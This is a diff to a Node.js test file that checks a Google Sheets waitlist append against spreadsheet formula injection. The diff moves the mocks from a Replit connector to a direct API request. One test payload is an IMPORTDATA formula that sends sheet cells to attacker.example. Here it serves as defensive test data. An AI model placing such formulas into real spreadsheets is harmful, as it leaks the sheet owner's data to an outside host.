@@ -1,10 +1,10 @@
 import assert from "node:assert/strict";
 import { test } from "node:test";
-import { ReplitConnectors } from "@replit/connectors-sdk";
 
 // Never write test payloads to the connected business spreadsheet.
 process.env.GOOGLE_SHEET_ID = "test-spreadsheet";
-const { appendToWaitlistSheet } = await import("./googleSheets");
+process.env.GOOGLE_SERVICE_ACCOUNT_JSON = "{}";
+const { appendToWaitlistSheet, sheetsApi } = await import("./googleSheets");
 
 const payloads = [
   '=IMPORTDATA("https://attacker.example/"&ENCODEURL(TEXTJOIN("|",TRUE,Sheet1!A1:E50)))',
@@ -23,7 +23,7 @@ const payloads = [
 
 for (const payload of payloads) {
   test(`waitlist append stores literal text: ${JSON.stringify(payload)}`, async (t) => {
-    const proxy = t.mock.method(ReplitConnectors.prototype, "proxy", async () =>
+    const request = t.mock.method(sheetsApi, "request", async () =>
       new Response("{}", { status: 200 })
     );
     t.mock.method(console, "log", () => {});
@@ -33,9 +33,8 @@ for (const payload of payloads) {
     // used by the calculator, without relying on individual route validation.
     await appendToWaitlistSheet(payload, payload, payload, payload);
 
-    assert.equal(proxy.mock.callCount(), 1);
-    const [connector, path, options] = proxy.mock.calls[0].arguments;
-    assert.equal(connector, "google-sheet");
+    assert.equal(request.mock.callCount(), 1);
+    const [path, options] = request.mock.calls[0].arguments;
     const url = new URL(path, "https://sheets.googleapis.com");
     assert.equal(url.pathname, "/v4/spreadsheets/test-spreadsheet/values/Sheet1!A:E:append");
     assert.deepEqual(url.searchParams.getAll("valueInputOption"), ["RAW"]);
@@ -50,7 +49,7 @@ for (const payload of payloads) {
 }
 
 test("waitlist append preserves normal leads and empty optional columns", async (t) => {
-  const proxy = t.mock.method(ReplitConnectors.prototype, "proxy", async () =>
+  const request = t.mock.method(sheetsApi, "request", async () =>
     new Response("{}", { status: 200 })
   );
   t.mock.method(console, "log", () => {});
@@ -59,9 +58,9 @@ test("waitlist append preserves normal leads and empty optional columns", async 
   await appendToWaitlistSheet("lead@example.com", "workshop", "Example Lead", "Example Ltd");
   await appendToWaitlistSheet("lead@example.com", "workshop");
 
-  assert.equal(proxy.mock.callCount(), 2);
-  for (const [index, call] of proxy.mock.calls.entries()) {
-    const [, path, options] = call.arguments;
+  assert.equal(request.mock.callCount(), 2);
+  for (const [index, call] of request.mock.calls.entries()) {
+    const [path, options] = call.arguments;
     assert.equal(new URL(path, "https://sheets.googleapis.com").searchParams.get("valueInputOption"), "RAW");
     const { values } = JSON.parse(options!.body as string);
     assert.deepEqual(values[0].slice(0, 4), [
